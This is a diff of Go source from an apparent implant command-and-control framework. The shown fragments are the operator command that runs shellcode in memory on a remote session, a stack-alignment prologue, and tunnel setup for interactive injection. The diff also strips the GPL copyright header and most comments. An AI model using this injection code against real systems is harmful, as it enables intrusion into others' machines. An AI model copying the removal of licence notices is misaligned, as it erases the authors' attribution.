@@ -1,22 +1,5 @@
 package exec
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2019  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
 
 import (
 	"bufio"
@@ -49,7 +32,6 @@ const (
 	imageFileDLLMask                     = 0x2000
 )
 
-// ExecuteShellcodeCmd - Execute shellcode in-memory.
 func ExecuteShellcodeCmd(cmd *cobra.Command, con *console.PhantomClient, args []string) {
 	session, beacon := con.ActiveTarget.GetInteractive()
 	if session == nil && beacon == nil {
@@ -164,7 +146,6 @@ func ExecuteShellcodeCmd(cmd *cobra.Command, con *console.PhantomClient, args []
 	}
 }
 
-// PrintExecuteShellcode - Display result of shellcode execution.
 func PrintExecuteShellcode(task *phantompb.Task, con *console.PhantomClient) {
 	if task.Response.GetErr() != "" {
 		con.PrintErrorf("%s\n", task.Response.GetErr())
@@ -347,22 +328,20 @@ func getExecuteShellcodeDonutArch(arch string) int {
 
 func addExecuteShellcodeStackCheck(shellcode []byte) []byte {
 	stackCheckPrologue := []byte{
-		0x48, 0x83, 0xE4, 0xF0, // and rsp,0xfffffffffffffff0
-		0x48, 0x83, 0xC4, 0x08, // add rsp,0x8
+		0x48, 0x83, 0xE4, 0xF0,
+		0x48, 0x83, 0xC4, 0x08,
 	}
 	return append(stackCheckPrologue, shellcode...)
 }
 
 func executeInteractive(cmd *cobra.Command, hostProc string, shellcode []byte, rwxPages bool, con *console.PhantomClient) {
-	// Check active session
 	session := con.ActiveTarget.GetSessionInteractive()
 	if session == nil {
 		return
 	}
-	// Start remote process and tunnel
 	noPty := false
 	if session.GetOS() == "windows" {
-		noPty = true // Windows of course doesn't have PTYs
+		noPty = true
 	}
 
 	rpcTunnel, err := con.Rpc.CreateTunnel(context.Background(), &phantompb.Tunnel{
@@ -400,7 +379,6 @@ func executeInteractive(cmd *cobra.Command, hostProc string, shellcode []byte, r
 		con.PrintErrorf("%s\n", err)
 		return
 	}
-	// Retrieve PID and start remote task
 	pid := shell.GetPid()
 
 	ctrl := make(chan bool)
